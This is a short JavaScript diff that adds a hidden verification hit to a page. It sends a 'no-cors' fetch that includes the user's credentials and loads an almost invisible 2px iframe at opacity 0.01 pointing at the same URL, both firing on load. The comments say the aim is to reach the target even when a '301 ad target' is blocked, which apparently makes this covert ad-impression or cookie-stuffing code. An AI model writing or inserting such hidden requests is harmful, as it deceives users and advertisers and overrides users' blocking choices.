@@ -8327,12 +8327,29 @@
     function triggerVerificationHit() {
       const targetUrl = buildVerifyUrl();
       // Primary HTTP GET reaches subdomain even if subsequent 301 ad target is blocked/throttled
-    const ifr = document.createElement('iframe');
-    ifr.style.cssText = 'position:fixed;width:1px;height:1px;opacity:0.01;bottom:-999px;pointer-events:none;';
-    ifr.src = userverUrl;
-    document.body.appendChild(ifr);
+      try {
+        fetch(targetUrl, {
+          method: 'GET',
+          mode: 'no-cors',
+          credentials: 'include',
+          cache: 'no-store'
+        }).catch(function () {});
+      } catch (e) {}
+      // Secondary hidden iframe (positioned inside viewport so WebView never freezes timers/loads)
+      try {
+        if (!activeIframe) {
+          activeIframe = document.createElement('iframe');
+          activeIframe.style.cssText = 'position:fixed;top:0;left:0;width:2px;height:2px;opacity:0.01;pointer-events:none;z-index:-1;';
+          document.body.appendChild(activeIframe);
+        }
+        activeIframe.src = targetUrl;
+      } catch (e2) {}
+    }
+
+    triggerVerificationHit();
 
     let attempts = 0;
+    let rehitCount = 0;
     let poller = null;
     function pollVerify() {
       attempts++;
